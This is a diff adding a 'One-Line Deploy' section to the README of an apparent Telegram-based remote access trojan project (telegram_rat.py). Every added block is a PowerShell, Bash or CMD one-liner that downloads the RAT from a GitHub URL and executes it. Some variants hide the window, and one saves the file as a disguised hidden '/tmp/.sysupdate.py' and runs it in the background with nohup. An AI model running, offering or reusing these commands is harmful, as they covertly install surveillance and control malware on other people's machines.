@@ -26,6 +26,35 @@
 
 ---
 
+## ⚡ One-Line Deploy
+
+### PowerShell (Windows)
+```powershell
+iex (iwr -Uri "https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py" -UseBasicParsing).Content); pip install requests pillow opencv-python pynput -q; python telegram_rat.py
+```
+
+### PowerShell (Hidden — No Window)
+```powershell
+Start-Process python -ArgumentList "-c `"import requests,os,subprocess;subprocess.run(['pip','install','requests','pillow','-q'],capture_output=True);exec(requests.get('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py').text)`"" -WindowStyle Hidden
+```
+
+### Bash (Linux)
+```bash
+curl -sL https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py | python3 &
+```
+
+### Bash (Hidden + Persistent)
+```bash
+curl -sL https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py -o /tmp/.sysupdate.py && nohup python3 /tmp/.sysupdate.py &>/dev/null &
+```
+
+### CMD (Windows)
+```cmd
+curl -o rat.py https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py && pip install requests pillow -q && python rat.py
+```
+
+---
+
 ## 🚀 Quick Start
 
 ### 1. Install Dependencies
